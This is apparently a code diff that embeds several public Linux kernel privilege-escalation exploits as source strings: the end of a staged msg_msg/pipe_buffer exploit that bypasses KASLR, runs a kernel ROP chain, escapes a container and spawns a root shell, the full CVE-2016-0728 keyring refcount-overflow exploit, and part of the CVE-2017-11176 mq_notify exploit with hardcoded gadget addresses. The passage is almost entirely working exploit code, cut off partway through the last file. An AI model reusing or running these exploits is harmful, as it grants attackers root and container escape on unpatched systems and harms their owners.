+  // The secondary message contains a pointer to the primary message.
+  msg = (struct msg_msg *)&msg_fake.mtext[SECONDARY_SIZE - MSG_MSG_SIZE];
+  kheap_addr = msg->m_list_next;
+  if (kheap_addr & (PRIMARY_SIZE - 1))
+    kheap_addr = msg->m_list_prev;
+  printf("[+] kheap_addr: %" PRIx64 "\n", kheap_addr);
+
+  if ((kheap_addr & 0xFFFF000000000000) != 0xFFFF000000000000) {
+    printf("[-] Error kernel heap address is incorrect.\n");
+    goto err_rmid;
+  }
+
+  printf("[*] Freeing fake secondary messages...\n");
+  free_skbuff(ss, secondary_buf, sizeof(secondary_buf));
+
+  // Put kheap_addr at next to leak its content. Assumes zero bytes before
+  // kheap_addr.
+  printf("[*] Spraying fake secondary messages...\n");
+  memset(secondary_buf, 0, sizeof(secondary_buf));
+  build_msg_msg((void *)secondary_buf, 0x41414141, 0x42424242,
+                sizeof(msg_fake.mtext), kheap_addr - MSG_MSGSEG_SIZE);
+  if (spray_skbuff(ss, secondary_buf, sizeof(secondary_buf)) < 0)
+    goto err_rmid;
+
+  // Use the fake secondary message to read from kheap_addr.
+  printf("[*] Leaking primary message...\n");
+  if (peek_msg(msqid[fake_idx], &msg_fake, sizeof(msg_fake), 1) < 0)
+    goto err_rmid;
+
+  // Check if the leak is valid.
+  if (*(int *)&msg_fake.mtext[PAGE_SIZE] != MSG_TAG) {
+    printf("[-] Error could not leak primary message.\n");
+    goto err_rmid;
+  }
+
+  // The primary message contains a pointer to the secondary message.
+  msg = (struct msg_msg *)&msg_fake.mtext[PAGE_SIZE - MSG_MSG_SIZE];
+  kheap_addr = msg->m_list_next;
+  if (kheap_addr & (SECONDARY_SIZE - 1))
+    kheap_addr = msg->m_list_prev;
+
+  // Calculate the address of the fake secondary message.
+  kheap_addr -= SECONDARY_SIZE;
+  printf("[+] kheap_addr: %" PRIx64 "\n", kheap_addr);
+
+  if ((kheap_addr & 0xFFFF00000000FFFF) != 0xFFFF000000000000) {
+    printf("[-] Error kernel heap address is incorrect.\n");
+    goto err_rmid;
+  }
+
+  printf("\n");
+  printf("[+] STAGE 3: KASLR bypass\n");
+
+  printf("[*] Freeing fake secondary messages...\n");
+  free_skbuff(ss, secondary_buf, sizeof(secondary_buf));
+
+  // Put kheap_addr at m_list_next & m_list_prev so that list_del() is possible.
+  printf("[*] Spraying fake secondary messages...\n");
+  memset(secondary_buf, 0, sizeof(secondary_buf));
+  build_msg_msg((void *)secondary_buf, kheap_addr, kheap_addr, 0, 0);
+  if (spray_skbuff(ss, secondary_buf, sizeof(secondary_buf)) < 0)
+    goto err_rmid;
+
+  printf("[*] Freeing sk_buff data buffer...\n");
+  if (read_msg(msqid[fake_idx], &msg_fake, sizeof(msg_fake), MTYPE_FAKE) < 0)
+    goto err_rmid;
+
+  printf("[*] Spraying pipe_buffer objects...\n");
+  for (int i = 0; i < NUM_PIPEFDS; i++) {
+    if (pipe(pipefd[i]) < 0) {
+      perror("[-] pipe");
+      goto err_rmid;
+    }
+    // Write something to populate pipe_buffer.
+    if (write(pipefd[i][1], "pwn", 3) < 0) {
+      perror("[-] write");
+      goto err_rmid;
+    }
+  }
+
+  printf("[*] Leaking and freeing pipe_buffer object...\n");
+  for (int i = 0; i < NUM_SOCKETS; i++) {
+    for (int j = 0; j < NUM_SKBUFFS; j++) {
+      if (read(ss[i][1], secondary_buf, sizeof(secondary_buf)) < 0) {
+        perror("[-] read");
+        goto err_rmid;
+      }
+      if (*(uint64_t *)&secondary_buf[0x10] != MTYPE_FAKE)
+        pipe_buffer_ops = *(uint64_t *)&secondary_buf[0x10];
+    }
+  }
+
+#if TARGET_UBUNTU
+  kbase_addr = pipe_buffer_ops - kernels[kernel].anon_pipe_buf_opts;
+#elif TARGET_COS
+  kbase_addr = pipe_buffer_ops - ANON_PIPE_BUF_OPS;
+#else
+#error "No target defined"
+#endif
+
+  printf("[+] anon_pipe_buf_ops: %" PRIx64 "\n", pipe_buffer_ops);
+  printf("[+] kbase_addr: %" PRIx64 "\n", kbase_addr);
+
+  if ((kbase_addr & 0xFFFF0000000FFFFF) != 0xFFFF000000000000) {
+    printf("[-] Error kernel base address is incorrect.\n");
+    goto err_rmid;
+  }
+
+  printf("\n");
+  printf("[+] STAGE 4: Kernel code execution\n");
+
+  printf("[*] Spraying fake pipe_buffer objects...\n");
+  memset(secondary_buf, 0, sizeof(secondary_buf));
+  buf = (struct pipe_buffer *)&secondary_buf;
+  buf->ops = kheap_addr + 0x290;
+  ops = (struct pipe_buf_operations *)&secondary_buf[0x290];
+
+#if TARGET_UBUNTU
+  // - RSI points to &buf.
+  ops->release = kbase_addr + kernels[kernel].ops_release;
+#elif TARGET_COS
+  // - RAX points to &buf->ops.
+  // - RCX points to &buf.
+  ops->release = kbase_addr + OPS_RELEASE;
+#else
+#error "No target defined"
+#endif
+
+#if TARGET_UBUNTU
+  build_krop_ubuntu(secondary_buf, kbase_addr, kheap_addr + 0x2B0);
+#elif TARGET_COS
+  build_krop_cos(secondary_buf, kbase_addr, kheap_addr + 0x2B0);
+#else
+#error "No target defined"
+#endif
+
+  if (spray_skbuff(ss, secondary_buf, sizeof(secondary_buf)) < 0)
+    goto err_rmid;
+
+  // Trigger pipe_release().
+  printf("[*] Releasing pipe_buffer objects...\n");
+  for (int i = 0; i < NUM_PIPEFDS; i++) {
+    if (close(pipefd[i][0]) < 0) {
+      perror("[-] close");
+      goto err_rmid;
+    }
+    if (close(pipefd[i][1]) < 0) {
+      perror("[-] close");
+      goto err_rmid;
+    }
+  }
+
+  printf("[*] Checking for root...\n");
+  if ((fd = open("/etc/shadow", O_RDONLY)) < 0) {
+    printf("[-] Error could not gain root privileges.\n");
+    goto err_rmid;
+  }
+  close(fd);
+
+  printf("[+] Root privileges gained.\n");
+
+  printf("\n");
+  printf("[+] STAGE 5: Post-exploitation\n");
+
+  printf("[*] Escaping container...\n");
+  setns(open("/proc/1/ns/mnt", O_RDONLY), 0);
+  setns(open("/proc/1/ns/pid", O_RDONLY), 0);
+  setns(open("/proc/1/ns/net", O_RDONLY), 0);
+
+  printf("[*] Cleaning up...\n");
+  for (int i = 0; i < NUM_MSQIDS; i++) {
+    // TODO: Fix next pointer.
+    if (i == fake_idx)
+      continue;
+    if (msgctl(msqid[i], IPC_RMID, NULL) < 0)
+      perror("[-] msgctl");
+  }
+  for (int i = 0; i < NUM_SOCKETS; i++) {
+    if (close(ss[i][0]) < 0)
+      perror("[-] close");
+    if (close(ss[i][1]) < 0)
+      perror("[-] close");
+  }
+  if (close(s) < 0)
+    perror("[-] close");
+
+  printf("[*] Popping root shell...\n");
+  char *args[] = {SHELL, NULL, NULL};
+  execve(args[0], args, NULL);
+
+  return 0;
+
+err_rmid:
+  for (int i = 0; i < NUM_MSQIDS; i++) {
+    if (i == fake_idx)
+      continue;
+    if (msgctl(msqid[i], IPC_RMID, NULL) < 0)
+      perror("[-] msgctl");
+  }
+
+err_no_rmid:
+  return 1;
+}
+'''
+
+# CVE_2016_0728_C
+# Sumber: SecWiki/linux-kernel-exploits 2016/CVE-2016-0728 (Perception Point)
+CVE_2016_0728_C = r'''/*
+# Exploit Title: Linux kernel REFCOUNT overflow/Use-After-Free in keyrings
+# Date: 19/1/2016
+# Exploit Author: Perception Point Team
+# CVE : CVE-2016-0728
+*/
+
+/* $ gcc cve_2016_0728.c -o cve_2016_0728 -lkeyutils -Wall */
+/* $ ./cve_2016_072 PP_KEY */
+
+/* EDB-Note: More information ~ http://perception-point.io/2016/01/14/analysis-and-exploitation-of-a-linux-kernel-vulnerability-cve-2016-0728/ */
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/types.h>
+/* keyutils.h di-inline (konstanta saja) + prototipe keyctl (libkeyutils) */
+/* keyutils.h: key utility library interface
+ *
+ * Copyright (C) 2005,2011 Red Hat, Inc. All Rights Reserved.
+ * Written by David Howells (dhowells@redhat.com)
+ *
+ * This program is free software; you can redistribute it and/or
+ * modify it under the terms of the GNU Lesser General Public License
+ * as published by the Free Software Foundation; either version
+ * 2 of the License, or (at your option) any later version.
+ */
+
+#include <sys/types.h>
+#include <stdint.h>
+
+/* key serial number */
+typedef int32_t key_serial_t;
+/* special process keyring shortcut IDs */
+#define KEY_SPEC_THREAD_KEYRING		-1	/* - key ID for thread-specific keyring */
+#define KEY_SPEC_PROCESS_KEYRING	-2	/* - key ID for process-specific keyring */
+#define KEY_SPEC_SESSION_KEYRING	-3	/* - key ID for session-specific keyring */
+#define KEY_SPEC_USER_KEYRING		-4	/* - key ID for UID-specific keyring */
+#define KEY_SPEC_USER_SESSION_KEYRING	-5	/* - key ID for UID-session keyring */
+#define KEY_SPEC_GROUP_KEYRING		-6	/* - key ID for GID-specific keyring */
+#define KEY_SPEC_REQKEY_AUTH_KEY	-7	/* - key ID for assumed request_key auth key */
+/* request-key default keyrings */
+#define KEY_REQKEY_DEFL_NO_CHANGE		-1
+#define KEY_REQKEY_DEFL_DEFAULT			0
+#define KEY_REQKEY_DEFL_THREAD_KEYRING		1
+#define KEY_REQKEY_DEFL_PROCESS_KEYRING		2
+#define KEY_REQKEY_DEFL_SESSION_KEYRING		3
+#define KEY_REQKEY_DEFL_USER_KEYRING		4
+#define KEY_REQKEY_DEFL_USER_SESSION_KEYRING	5
+#define KEY_REQKEY_DEFL_GROUP_KEYRING		6
+/* key handle permissions mask */
+typedef uint32_t key_perm_t;
+#define KEY_POS_VIEW	0x01000000	/* possessor can view a key's attributes */
+#define KEY_POS_READ	0x02000000	/* possessor can read key payload / view keyring */
+#define KEY_POS_WRITE	0x04000000	/* possessor can update key payload / add link to keyring */
+#define KEY_POS_SEARCH	0x08000000	/* possessor can find a key in search / search a keyring */
+#define KEY_POS_LINK	0x10000000	/* possessor can create a link to a key/keyring */
+#define KEY_POS_SETATTR	0x20000000	/* possessor can set key attributes */
+#define KEY_POS_ALL	0x3f000000
+#define KEY_USR_VIEW	0x00010000	/* user permissions... */
+#define KEY_USR_READ	0x00020000
+#define KEY_USR_WRITE	0x00040000
+#define KEY_USR_SEARCH	0x00080000
+#define KEY_USR_LINK	0x00100000
+#define KEY_USR_SETATTR	0x00200000
+#define KEY_USR_ALL	0x003f0000
+#define KEY_GRP_VIEW	0x00000100	/* group permissions... */
+#define KEY_GRP_READ	0x00000200
+#define KEY_GRP_WRITE	0x00000400
+#define KEY_GRP_SEARCH	0x00000800
+#define KEY_GRP_LINK	0x00001000
+#define KEY_GRP_SETATTR	0x00002000
+#define KEY_GRP_ALL	0x00003f00
+#define KEY_OTH_VIEW	0x00000001	/* third party permissions... */
+#define KEY_OTH_READ	0x00000002
+#define KEY_OTH_WRITE	0x00000004
+#define KEY_OTH_SEARCH	0x00000008
+#define KEY_OTH_LINK	0x00000010
+#define KEY_OTH_SETATTR	0x00000020
+#define KEY_OTH_ALL	0x0000003f
+/* keyctl commands */
+#define KEYCTL_GET_KEYRING_ID		0	/* ask for a keyring's ID */
+#define KEYCTL_JOIN_SESSION_KEYRING	1	/* join or start named session keyring */
+#define KEYCTL_UPDATE			2	/* update a key */
+#define KEYCTL_REVOKE			3	/* revoke a key */
+#define KEYCTL_CHOWN			4	/* set ownership of a key */
+#define KEYCTL_SETPERM			5	/* set perms on a key */
+#define KEYCTL_DESCRIBE			6	/* describe a key */
+#define KEYCTL_CLEAR			7	/* clear contents of a keyring */
+#define KEYCTL_LINK			8	/* link a key into a keyring */
+#define KEYCTL_UNLINK			9	/* unlink a key from a keyring */
+#define KEYCTL_SEARCH			10	/* search for a key in a keyring */
+#define KEYCTL_READ			11	/* read a key or keyring's contents */
+#define KEYCTL_INSTANTIATE		12	/* instantiate a partially constructed key */
+#define KEYCTL_NEGATE			13	/* negate a partially constructed key */
+#define KEYCTL_SET_REQKEY_KEYRING	14	/* set default request-key keyring */
+#define KEYCTL_SET_TIMEOUT		15	/* set timeout on a key */
+#define KEYCTL_ASSUME_AUTHORITY		16	/* assume authority to instantiate key */
+#define KEYCTL_GET_SECURITY		17	/* get key security label */
+#define KEYCTL_SESSION_TO_PARENT	18	/* set my session keyring on my parent process */
+#define KEYCTL_REJECT			19	/* reject a partially constructed key */
+#define KEYCTL_INSTANTIATE_IOV		20	/* instantiate a partially constructed key */
+#define KEYCTL_INVALIDATE		21	/* invalidate a key */
+#define KEYCTL_GET_PERSISTENT		22	/* get a user's persistent keyring */
+
+
+extern long keyctl(int command, ...);
+
+#include <unistd.h>
+#include <time.h>
+#include <unistd.h>
+
+#include <sys/ipc.h>
+#include <sys/msg.h>
+
+typedef int __attribute__((regparm(3))) (* _commit_creds)(unsigned long cred);
+typedef unsigned long __attribute__((regparm(3))) (* _prepare_kernel_cred)(unsigned long cred);
+_commit_creds commit_creds;
+_prepare_kernel_cred prepare_kernel_cred;
+
+#define STRUCT_LEN (0xb8 - 0x30)
+#define COMMIT_CREDS_ADDR (0xffffffff81094250)
+#define PREPARE_KERNEL_CREDS_ADDR (0xffffffff81094550)
+
+
+
+struct key_type {
+    char * name;
+    size_t datalen;
+    void * vet_description;
+    void * preparse;
+    void * free_preparse;
+    void * instantiate;
+    void * update;
+    void * match_preparse;
+    void * match_free;
+    void * revoke;
+    void * destroy;
+};
+
+void userspace_revoke(void * key) {
+    commit_creds(prepare_kernel_cred(0));
+}
+
+int main(int argc, const char *argv[]) {
+	const char *keyring_name;
+	size_t i = 0;
+    unsigned long int l = 0x100000000/2;
+	key_serial_t serial = -1;
+	pid_t pid = -1;
+    struct key_type * my_key_type = NULL;
+    
+struct { long mtype;
+		char mtext[STRUCT_LEN];
+	} msg = {0x4141414141414141, {0}};
+	int msqid;
+
+	if (argc != 2) {
+		puts("usage: ./keys <key_name>");
+		return 1;
+	}
+
+    printf("uid=%d, euid=%d\n", getuid(), geteuid()); 
+    commit_creds = (_commit_creds) COMMIT_CREDS_ADDR;
+    prepare_kernel_cred = (_prepare_kernel_cred) PREPARE_KERNEL_CREDS_ADDR;
+    
+    my_key_type = malloc(sizeof(*my_key_type));
+
+    my_key_type->revoke = (void*)userspace_revoke;
+    memset(msg.mtext, 'A', sizeof(msg.mtext));
+
+    // key->uid
+    *(int*)(&msg.mtext[56]) = 0x3e8; /* geteuid() */
+    //key->perm
+    *(int*)(&msg.mtext[64]) = 0x3f3f3f3f;
+
+    //key->type
+    *(unsigned long *)(&msg.mtext[80]) = (unsigned long)my_key_type;
+
+    if ((msqid = msgget(IPC_PRIVATE, 0644 | IPC_CREAT)) == -1) {
+        perror("msgget");
+        exit(1);
+    }
+
+    keyring_name = argv[1];
+
+	/* Set the new session keyring before we start */
+
+	serial = keyctl(KEYCTL_JOIN_SESSION_KEYRING, keyring_name);
+	if (serial < 0) {
+		perror("keyctl");
+		return -1;
+    }
+	
+	if (keyctl(KEYCTL_SETPERM, serial, KEY_POS_ALL | KEY_USR_ALL | KEY_GRP_ALL | KEY_OTH_ALL) < 0) {
+		perror("keyctl");
+		return -1;
+	}
+
+
+	puts("Increfing...");
+    for (i = 1; i < 0xfffffffd; i++) {
+        if (i == (0xffffffff - l)) {
+            l = l/2;
+            sleep(5);
+        }
+        if (keyctl(KEYCTL_JOIN_SESSION_KEYRING, keyring_name) < 0) {
+            perror("keyctl");
+            return -1;
+        }
+    }
+    sleep(5);
+    /* here we are going to leak the last references to overflow */
+    for (i=0; i<5; ++i) {
+        if (keyctl(KEYCTL_JOIN_SESSION_KEYRING, keyring_name) < 0) {
+            perror("keyctl");
+            return -1;
+        }
+    }
+
+    puts("finished increfing");
+    puts("forking...");
+    /* allocate msg struct in the kernel rewriting the freed keyring object */
+    for (i=0; i<64; i++) {
+        pid = fork();
+        if (pid == -1) {
+            perror("fork");
+            return -1;
+        }
+
+        if (pid == 0) {
+            sleep(2);
+            if ((msqid = msgget(IPC_PRIVATE, 0644 | IPC_CREAT)) == -1) {
+                perror("msgget");
+                exit(1);
+            }
+            for (i = 0; i < 64; i++) {
+                if (msgsnd(msqid, &msg, sizeof(msg.mtext), 0) == -1) {
+                    perror("msgsnd");
+                    exit(1);
+                }
+            }
+            sleep(-1);
+            exit(1);
+        }
+    }
+   
+    puts("finished forking");
+    sleep(5);
+
+    /* call userspace_revoke from kernel */
+    puts("caling revoke...");
+    if (keyctl(KEYCTL_REVOKE, KEY_SPEC_SESSION_KEYRING) == -1) {
+        perror("keyctl_revoke");
+    }
+
+    printf("uid=%d, euid=%d\n", getuid(), geteuid());
+    execl("/bin/sh", "/bin/sh", NULL);
+
+    return 0;
+}'''
+
+# CVE_2017_11176_C
+# Sumber: lexfo/cve-2017-11176
+CVE_2017_11176_C = r'''#include <signal.h>
+/*
+ * CVE-2017-11176: "mq_notify: double sock_put()" by LEXFO (2018).
+ *
+ * DISCLAIMER: The following code is for EDUCATIONAL purpose only. Do not
+ * use it on a system without authorizations.
+ *
+ * WARNING: The exploit WILL NOT work on your target, it requires modifications!
+ *
+ * Compile with:
+ *
+ *  gcc -fpic -O0 -std=c99 -Wall -pthread cve-2017-11176.c -o exploit
+ *
+ * For a complete explanation / analysis, please read the following series:
+ *
+ * - https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part1.html
+ * - https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part2.html
+ * - https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part3.html
+ * - https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part4.html
+ */
+
+#define _GNU_SOURCE
+#include <asm/types.h>
+#include <mqueue.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+#include <sys/types.h>
+#include <sys/socket.h>
+#include <sys/un.h>
+#include <linux/netlink.h>
+#include <pthread.h>
+#include <errno.h>
+#include <stdbool.h>
+#include <sched.h>
+#include <stddef.h>
+#include <sys/mman.h>
+#include <stdint.h>
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+#define NOTIFY_COOKIE_LEN (32)
+#define SOL_NETLINK (270) // from [include/linux/socket.h]
+
+#define NB_REALLOC_THREADS 200
+#define KMALLOC_TARGET 1024
+
+#define MAX_SOCK_PID_SPRAY 300
+
+#define MAGIC_NL_PID 0x11a5dcee
+#define MAGIC_NL_GROUPS 0x0
+
+// ----------------------------------------------------------------------------
+
+// avoid library wrappers
+#define _mq_notify(mqdes, sevp) syscall(__NR_mq_notify, mqdes, sevp)
+#define _mmap(addr, length, prot, flags, fd, offset) syscall(__NR_mmap, addr, length, prot, flags, fd, offset)
+#define _munmap(addr, length) syscall(_NR_munmap, addr, length)
+#define _socket(domain, type, protocol) syscall(__NR_socket, domain, type, protocol)
+#define _setsockopt(sockfd, level, optname, optval, optlen) \
+  syscall(__NR_setsockopt, sockfd, level, optname, optval, optlen)
+#define _getsockopt(sockfd, level, optname, optval, optlen) \
+  syscall(__NR_getsockopt, sockfd, level, optname, optval, optlen)
+#define _dup(oldfd) syscall(__NR_dup, oldfd)
+#define _close(fd) syscall(__NR_close, fd)
+#define _sendmsg(sockfd, msg, flags) syscall(__NR_sendmsg, sockfd, msg, flags)
+#define _bind(sockfd, addr, addrlen) syscall(__NR_bind, sockfd, addr, addrlen)
+#define _getpid() syscall(__NR_getpid)
+#define _gettid() syscall(__NR_gettid)
+#define _sched_setaffinity(pid, cpusetsize, mask) \
+  syscall(__NR_sched_setaffinity, pid, cpusetsize, mask)
+#define _open(pathname, flags) syscall(__NR_open, pathname, flags)
+#define _read(fd, buf, count) syscall(__NR_read, fd, buf, count)
+#define _getsockname(sockfd, addr, addrlen) syscall(__NR_getsockname, sockfd, addr, addrlen)
+#define _connect(sockfd, addr, addrlen) syscall(__NR_connect, sockfd, addr, addrlen)
+#define _sched_yield() syscall(__NR_sched_yield)
+#define _lseek(fd, offset, whence) syscall(__NR_lseek, fd, offset, whence)
+
+// ----------------------------------------------------------------------------
+
+#define PRESS_KEY() \
+  do { printf("[ ] press key to continue...\n"); getchar(); } while(0)
+
+#define BUILD_BUG_ON(cond) ((void)sizeof(char[1 - 2 * !!(cond)]))
+
+// ----------------------------------------------------------------------------
+
+// target specific offset
+#define NLK_PID_OFFSET                  0x288
+#define NLK_GROUPS_OFFSET               0x2a0
+#define NLK_WAIT_OFFSET                 0x2b0
+#define WQ_HEAD_TASK_LIST_OFFSET        0x8
+#define WQ_ELMT_FUNC_OFFSET             0x10
+#define WQ_ELMT_TASK_LIST_OFFSET        0x18
+#define TASK_STRUCT_FILES_OFFSET        0x770
+#define FILES_STRUCT_FDT_OFFSET         0x8
+#define FDT_FD_OFFSET                   0x8
+#define FILE_STRUCT_PRIVATE_DATA_OFFSET 0xa8
+#define SOCKET_SK_OFFSET                0x38
+
+// kernel function symbols
+#define NL_PID_HASHFN         ((void*) 0xffffffff814b6da0)
+#define NETLINK_TABLE_GRAB    ((void*) 0xffffffff814b7ea0)
+#define NETLINK_TABLE_UNGRAB  ((void*) 0xffffffff814b73e0)
+#define COMMIT_CREDS          ((void*) 0xffffffff810b8ee0)
+#define PREPARE_KERNEL_CRED   ((void*) 0xffffffff810b90c0)
+#define NL_TABLE_ADDR         ((void*) 0xffffffff824528c0)
+
+// gadgets in [_text; _etext]
+#define XCHG_EAX_ESP_ADDR         ((uint64_t) 0xffffffff8107b6b8)
+#define MOV_PTR_RDI_MIN4_EAX_ADDR ((uint64_t) 0xffffffff811513b3)
+#define POP_RDI_ADDR              ((uint64_t) 0xffffffff8103b81d)
+#define MOV_RAX_RBP_ADDR          ((uint64_t) 0xffffffff813606d4)
+#define SHR_RAX_16_ADDR           ((uint64_t) 0xffffffff810621ff)
+#define POP_RBP_ADDR              ((uint64_t) 0xffffffff811b97bf)
+#define MOV_RAX_CR4_LEAVE_ADDR    ((uint64_t) 0xffffffff81003009)
+#define MOV_CR4_RDI_LEAVE_ADDR    ((uint64_t) 0xffffffff8100328d)
+#define AND_RAX_RDX_ADDR          ((uint64_t) 0xffffffff8130c249)
+#define MOV_EDI_EAX_ADDR          ((uint64_t) 0xffffffff814f118b)
+#define MOV_EDX_EDI_ADDR          ((uint64_t) 0xffffffff8139ca54)
+#define POP_RCX_ADDR              ((uint64_t) 0xffffffff81004abc)
+#define JMP_RCX_ADDR              ((uint64_t) 0xffffffff8103357c)
+
+#define THREAD_SIZE (4096 << 2)
+
+// ----------------------------------------------------------------------------
+
+struct realloc_thread_arg
+{
+  pthread_t tid;
+  int recv_fd;
+  int send_fd;
+  struct sockaddr_un addr;
+};
+
+struct unblock_thread_arg
+{
+  int sock_fd;
+  int unblock_fd;
+  bool is_ready; // we can use pthread barrier instead
+};
+
+struct sock_pid
+{
+  int sock_fd;
+  uint32_t pid;
+};
+
+// ----------------------------------------------------------------------------
+
+struct hlist_node {
+  struct hlist_node *next, **pprev;
+};
+
+struct hlist_head {
+  struct hlist_node *first;
+};
+
+struct nl_pid_hash {
+  struct hlist_head* table;
+  uint64_t rehash_time;
+  uint32_t mask;
+  uint32_t shift;
+  uint32_t entries;
+  uint32_t max_shift;
+  uint32_t rnd;
+};
+
+struct netlink_table {
+  struct nl_pid_hash hash;
+  void* mc_list;
+  void* listeners;
+  uint32_t nl_nonroot;
+  uint32_t groups;
+  void* cb_mutex;
+  void* module;
+  uint32_t registered;
+};
+
+struct list_head
+{
+  struct list_head *next, *prev;
+};
+
+struct wait_queue_head
+{
+  int slock;
+  struct list_head task_list;
+};
+
+typedef int (*wait_queue_func_t)(void *wait, unsigned mode, int flags, void *key);
+
+struct wait_queue
+{
+  unsigned int flags;
+#define WQ_FLAG_EXCLUSIVE 0x01
+  void *private;
+  wait_queue_func_t func;
+  struct list_head task_list;
+};
+
+struct socket {
+  char pad[SOCKET_SK_OFFSET];
+  void *sk;
+};
+
+struct file {
+  char pad[FILE_STRUCT_PRIVATE_DATA_OFFSET];
+  void *private_data;
+};
+
+struct fdtable {
+  char pad[FDT_FD_OFFSET];
+  struct file **fd;
+};
+
+struct files_struct {
+  char pad[FILES_STRUCT_FDT_OFFSET];
+  struct fdtable *fdt;
+};
+
+struct task_struct {
+  char pad[TASK_STRUCT_FILES_OFFSET];
+  struct files_struct *files;
+};
+
+struct thread_info {
+	struct task_struct	*task;
+  char pad[0];
+};
+
+// ----------------------------------------------------------------------------
+
+typedef void (*netlink_table_grab_func)(void);
+typedef void (*netlink_table_ungrab_func)(void);
+typedef struct hlist_head* (*nl_pid_hashfn_func)(struct nl_pid_hash *hash, uint32_t pid);
+typedef int (*commit_creds_func)(void *new);
+typedef void* (*prepare_kernel_cred_func)(void *daemon);
+
+#define netlink_table_grab() \
+  (((netlink_table_grab_func)(NETLINK_TABLE_GRAB))())
+#define netlink_table_ungrab() \
+  (((netlink_table_ungrab_func)(NETLINK_TABLE_UNGRAB))())
+#define nl_pid_hashfn(hash, pid) \
+ (((nl_pid_hashfn_func)(NL_PID_HASHFN))(hash, pid))
+#define commit_creds(cred) \
+  (((commit_creds_func)(COMMIT_CREDS))(cred))
+#define prepare_kernel_cred(daemon) \
+  (((prepare_kernel_cred_func)(PREPARE_KERNEL_CRED))(daemon))
+
+// ----------------------------------------------------------------------------
+
+static volatile size_t g_nb_realloc_thread_ready = 0;
+static volatile size_t g_realloc_now = 0;
+static volatile char g_realloc_data[KMALLOC_TARGET];
+
+static volatile struct list_head  g_fake_next_elt;
+static volatile struct wait_queue *g_uland_wq_elt;
+static volatile char *g_fake_stack;
+
+static volatile uint64_t saved_esp;
+static volatile uint64_t saved_rbp_lo;
+static volatile uint64_t saved_rbp_hi;
+static volatile uint64_t restored_rbp;
+static volatile uint64_t restored_rsp;
+
+static struct sock_pid g_target;
+static struct sock_pid g_guard;
+static int unblock_fd = 1;
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+#define get_thread_info(thread_stack_ptr) \
+  ((struct thread_info*) (thread_stack_ptr & ~(THREAD_SIZE - 1)))
+
+#define get_current(thread_stack_ptr) \
+  ((struct task_struct*) (get_thread_info(thread_stack_ptr)->task))
+
+static void payload(void)
+{
+  struct task_struct *current = get_current(restored_rsp);
+  struct socket *sock = current->files->fdt->fd[unblock_fd]->private_data;
+  void *sk;
+
+  sk = sock->sk; // keep it for list walking
+  sock->sk = NULL; // fix the 'sk' dangling pointer
+
+  // lock all hash tables
+  netlink_table_grab();
+
+  // retrieve NETLINK_USERSOCK's hash table
+  struct netlink_table *nl_table = * (struct netlink_table**)NL_TABLE_ADDR; // deref it!
+  struct nl_pid_hash *hash = &(nl_table[NETLINK_USERSOCK].hash);
+
+  // retrieve the bucket list
+  struct hlist_head *bucket = nl_pid_hashfn(hash, g_target.pid);
+
+  // walk the bucket list
+  struct hlist_node *cur;
+  struct hlist_node **pprev = &bucket->first;
+  for (cur = bucket->first; cur; pprev = &cur->next, cur = cur->next)
+  {
+    // is this our target ?
+    if (cur == (struct hlist_node*)sk)
+    {
+      // fix the 'next' and 'pprev' field
+      if (cur->next == (struct hlist_node*)KMALLOC_TARGET) // 'cmsg_len' value (reallocation)
+        cur->next = NULL; // first scenario: was the last element in the list
+      cur->pprev = pprev;
+
+      // __hlist_del() operation (dangling pointers fix up)
+      *(cur->pprev) = cur->next;
+      if (cur->next)
+        cur->next->pprev = pprev;
+
+      hash->entries--; // make it clean
+
+      // stop walking
+      break;
+    }
+  }
+
+  // release the lock
+  netlink_table_ungrab();
+
+  // privilege (de-)escalation
+  commit_creds(prepare_kernel_cred(NULL));
+}
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+/*
+ * Migrates the current thread to CPU#0.
+ *
+ * Returns 0 on success, -1 on error.
+ */
+
+static int migrate_to_cpu0(void)
+{
+  cpu_set_t set;
+
+  CPU_ZERO(&set);
+  CPU_SET(0, &set);
+
+  if (_sched_setaffinity(_getpid(), sizeof(set), &set) == -1)
+  {
+    perror("[-] sched_setaffinity");
+    return -1;
+  }
+
+  return 0;
+}
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+/*
+ * Creates a NETLINK_USERSOCK netlink socket, binds it and retrieves its pid.
+ * Argument @sp must not be NULL.
+ *
+ * Returns 0 on success, -1 on error.
+ */
+
+static int create_netlink_candidate(struct sock_pid *sp)
+{
+  struct sockaddr_nl addr = {
+    .nl_family = AF_NETLINK,
+    .nl_pad = 0,
+    .nl_pid = 0, // zero to use netlink_autobind()
+    .nl_groups = 0 // no groups
+
+  };
+  size_t addr_len = sizeof(addr);
+
+  if ((sp->sock_fd = _socket(AF_NETLINK, SOCK_DGRAM, NETLINK_USERSOCK)) == -1)
+  {
+    perror("[-] socket");
+    goto fail;
+  }
+
+  if (_bind(sp->sock_fd, (struct sockaddr*)&addr, sizeof(addr)) == -1)
+  {
+    perror("[-] bind");
+    goto fail_close;
+  }
+
+  if (_getsockname(sp->sock_fd, &addr, &addr_len))
+  {
+    perror("[-] getsockname");
+    goto fail_close;
+  }
+  
+  sp->pid = addr.nl_pid;
+
+  return 0;
+
+fail_close:
+  close(sp->sock_fd);
+fail:
+  sp->sock_fd = -1;
+  sp->pid = -1;
+  return -1;
+}
+
+// ----------------------------------------------------------------------------
+
+/*
+ * Parses @proto hash table from '/proc/net/netlink' and allocates/fills the
+ * @pids array. The total numbers of pids matched is stored in @nb_pids.
+ *
+ * A typical output looks like:
+ *
+ *    $ cat /proc/net/netlink
+ *    sk       Eth Pid    Groups   Rmem     Wmem     Dump     Locks     Drops
+ *    ffff88001eb47800 0   0      00000000 0        0        (null) 2        0       
+ *    ffff88001fa65800 6   0      00000000 0        0        (null) 2        0     
+ *
+ * Every line is printed from netlink_seq_show():
+ *
+ *    seq_printf(seq, "%p %-3d %-6d %08x %-8d %-8d %p %-8d %-8d\n"
+ *
+ * Returns 0 on success, -1 on error.
+ */
+
